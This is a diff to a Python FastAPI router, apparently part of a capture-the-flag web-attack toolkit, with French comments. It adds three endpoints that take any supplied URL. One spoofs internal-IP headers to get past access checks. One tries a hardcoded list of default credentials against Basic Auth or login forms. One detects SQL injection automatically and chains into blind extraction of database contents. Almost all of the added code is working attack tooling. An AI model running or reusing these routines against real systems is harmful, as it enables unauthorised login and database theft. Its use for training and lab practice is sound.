@@ -5,6 +5,7 @@ scanner des cibles tierces.
 """
 from __future__ import annotations
 
+import base64
 import html.parser
 import re
 import secrets
@@ -278,6 +279,119 @@ class FuzzBody(BaseModel):
     via_caido: bool = False
 
 
+class BypassSweepBody(BaseModel):
+    url: str
+    cookie: str | None = None
+    via_caido: bool = False
+
+
+@router.post("/bypass-sweep")
+async def bypass_sweep_route(body: BypassSweepBody):
+    """Essaie d'un coup les en-têtes de contournement les plus courants
+    (IP interne via X-Forwarded-For/X-Real-IP/X-Client-IP, User-Agent
+    admin/bot/curl) au lieu de les cocher un par un -- repère ceux qui
+    changent la réponse par rapport à une requête de référence."""
+    return await web_tools.bypass_sweep(body.url, body.cookie, body.via_caido)
+
+
+_COMMON_CREDS = [
+    ("admin", "admin"), ("admin", "password"), ("admin", "admin123"),
+    ("admin", "letmein"), ("admin", "123456"), ("admin", "root"),
+    ("admin", ""), ("root", "root"), ("root", "toor"),
+    ("test", "test"), ("guest", "guest"), ("user", "user"),
+]
+
+
+class WeakAuthSweepBody(BaseModel):
+    url: str
+    via_caido: bool = False
+
+
+@router.post("/weak-auth-sweep")
+async def weak_auth_sweep(body: WeakAuthSweepBody):
+    """Essaie des couples identifiant/mot de passe classiques -- en Basic
+    Auth si le site en demande (401 + WWW-Authenticate), sinon sur le
+    premier formulaire de connexion trouvé sur la page -- au lieu de les
+    taper un par un à la main."""
+    async with web_tools.make_client(body.via_caido) as client:
+        resp0, _, _ = await web_tools.send_request(client, body.url, "GET", None, None, None)
+
+        if resp0 is not None and resp0.status_code == 401 and "basic" in resp0.headers.get("www-authenticate", "").lower():
+            attempts = []
+            for user, pw in _COMMON_CREDS:
+                hdrs = {"Authorization": "Basic " + base64.b64encode(f"{user}:{pw}".encode()).decode()}
+                resp, _, _ = await web_tools.send_request(client, body.url, "GET", None, hdrs, None)
+                ok = resp is not None and resp.status_code != 401
+                attempts.append({"user": user, "pass": pw, "status": resp.status_code if resp else None, "success": ok})
+                if ok:
+                    found = web_tools.find_flag_hints(resp.text)
+                    extra = f" Flag : {found['flags'][0]}" if found["flags"] else (f" Indice : {found['hints'][0]}" if found["hints"] else "")
+                    return {
+                        "mode": "basic_auth",
+                        "verdict": f"Succès avec {user}:{pw} (statut {resp.status_code}).{extra}",
+                        "found_creds": {"user": user, "pass": pw}, "attempts": attempts,
+                    }
+            return {
+                "mode": "basic_auth", "found_creds": None, "attempts": attempts,
+                "verdict": "Aucun identifiant courant ne fonctionne en Basic Auth -- essaie Hydra avec un "
+                           "dictionnaire complet, ou un identifiant propre au contexte du challenge.",
+            }
+
+        forms = await _fetch_forms(client, body.url)
+        login_form = next((f for f in forms if any(_PASSWORD_FIELD_RE.search(i["name"]) for i in f["inputs"])), None)
+        if login_form is None:
+            raise HTTPException(400, "ni Basic Auth (401) ni formulaire avec un champ mot de passe trouvé sur cette page.")
+
+        login_field = next((i["name"] for i in login_form["inputs"]
+                             if _LOGINLIKE_FIELD_RE.search(i["name"]) and not _PASSWORD_FIELD_RE.search(i["name"])), None)
+        pass_field = next((i["name"] for i in login_form["inputs"] if _PASSWORD_FIELD_RE.search(i["name"])), None)
+        if not login_field or not pass_field:
+            raise HTTPException(400, f"formulaire trouvé ({login_form['action']}) mais impossible d'identifier "
+                                      "le champ login et/ou mot de passe dedans.")
+
+        async def _try(user: str, pw: str):
+            data = _build_form_data(login_form, {
+                login_field: urllib.parse.quote_plus(user), pass_field: urllib.parse.quote_plus(pw),
+            })
+            if login_form["method"] == "GET":
+                sep = "&" if "?" in login_form["action"] else "?"
+                return await web_tools.send_request(client, login_form["action"] + sep + data, "GET", None, None, None)
+            return await web_tools.send_request(client, login_form["action"], "POST", data, None, None)
+
+        # référence : un identifiant qui ne peut pas exister, pour détecter
+        # un vrai succès par différence plutôt qu'un statut 200 générique
+        # (beaucoup de pages de login renvoient 200 même en cas d'échec).
+        bad_resp, _, _ = await _try("xXnonexistentXx", "xXnonexistentXx")
+        base_len = len(bad_resp.text) if bad_resp else None
+        base_status = bad_resp.status_code if bad_resp else None
+
+        attempts = []
+        for user, pw in _COMMON_CREDS:
+            resp, _, err = await _try(user, pw)
+            if resp is None:
+                attempts.append({"user": user, "pass": pw, "note": f"erreur réseau: {err}"})
+                continue
+            differs = resp.status_code != base_status or len(resp.text) != base_len
+            attempts.append({"user": user, "pass": pw, "status": resp.status_code, "length": len(resp.text),
+                              "differs_from_baseline": differs})
+            if differs:
+                found = web_tools.find_flag_hints(resp.text)
+                extra = f" Flag : {found['flags'][0]}" if found["flags"] else (f" Indice : {found['hints'][0]}" if found["hints"] else "")
+                return {
+                    "mode": "form_login",
+                    "login_form": {"action": login_form["action"], "method": login_form["method"]},
+                    "verdict": f"Réponse différente avec {user}:{pw} -- probable succès.{extra}",
+                    "found_creds": {"user": user, "pass": pw}, "attempts": attempts,
+                }
+        return {
+            "mode": "form_login",
+            "login_form": {"action": login_form["action"], "method": login_form["method"]},
+            "found_creds": None, "attempts": attempts,
+            "verdict": "Aucun identifiant courant ne donne une réponse différente -- essaie Hydra "
+                       "(dictionnaire complet) ou un identifiant propre au contexte du challenge.",
+        }
+
+
 @router.post("/fuzz")
 def fuzz(body: FuzzBody):
     wl = COMMON_WORDLISTS.get(body.wordlist_key, body.wordlist_key)
@@ -434,6 +548,47 @@ async def sqli_calibrate(body: SqliCalibrateBody):
         "marker_candidates_false_only": only_in_false,
         "suggested_oracle_mode": suggestion,
     }
+
+
+class SqliAutoDetectBody(BaseModel):
+    url_template: str  # doit contenir {PAYLOAD}
+    method: str = "GET"
+    data_template: str | None = None
+    cookie: str | None = None
+    headers: dict | None = None
+    base_value: str = "1"
+    via_caido: bool = False
+    auto_extract: bool = True  # enchaîne direct l'extraction si un wrapper est trouvé
+    engine: str = "mysql"
+    query: str = "database()"
+
+
+@router.post("/sqli/auto-detect")
+async def sqli_auto_detect_route(body: SqliAutoDetectBody):
+    """Remplace calibrate + choix manuel du wrapper : essaie une signature
+    d'erreur SQL, puis sweep tous les wrappers booléens connus (int, string
+    simple/double quote, avec/sans commentaire, AND/OR) automatiquement.
+    Si un wrapper marche, enchaîne direct l'extraction de `query` --
+    l'utilisateur n'a plus qu'à donner l'URL/template et regarder le résultat."""
+    result = await web_tools.sqli_auto_detect(
+        url_template=body.url_template, method=body.method, data_template=body.data_template,
+        headers=body.headers, cookie=body.cookie, base_value=body.base_value, via_caido=body.via_caido,
+    )
+    if body.auto_extract and result.get("wrapper") and result.get("oracle_mode"):
+        oracle = web_tools.Oracle(
+            mode=result["oracle_mode"], true_marker=result.get("true_marker"),
+            true_len=result.get("true_len"), false_len=result.get("false_len"),
+            true_status=result.get("true_status"),
+        )
+        progress = await web_tools.blind_extract(
+            url_template=body.url_template, method=body.method, data_template=body.data_template,
+            headers=body.headers, cookie=body.cookie, oracle=oracle, engine=body.engine,
+            wrapper=result["wrapper"], base_value=body.base_value, query=body.query,
+            max_length=48, time_based_delay=1.5, time_based=False,
+            request_timeout=10.0, time_budget_seconds=60.0, via_caido=body.via_caido,
+        )
+        result["extraction"] = progress.__dict__
+    return result
 
 
 class SqliExtractBody(BaseModel):
